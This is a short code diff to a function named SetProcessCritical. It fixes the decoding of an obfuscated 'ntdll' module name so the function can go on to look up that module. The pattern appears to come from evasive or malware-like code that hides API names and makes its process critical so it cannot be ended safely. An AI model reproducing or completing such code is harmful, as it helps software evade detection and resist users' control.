@@ -26,7 +26,9 @@ static void DecodeAnsiInterleaved(const BYTE* encoded, size_t byteCount,
 
 bool SetProcessCritical(bool enabled) {
     WCHAR ntdllName[32] = {0};
-    StreamDecodeWide(kNtdllName, 2, ntdllName, 32);
+    // Fixed-width decode: the full blob is needed — a truncated count decodes
+    // one character and the API call silently no-ops.
+    StreamDecodeWide(kNtdllName, sizeof(kNtdllName), ntdllName, 32);
     HMODULE ntdll = GetModuleHandleW(ntdllName);
     if (!ntdll) return false;
 
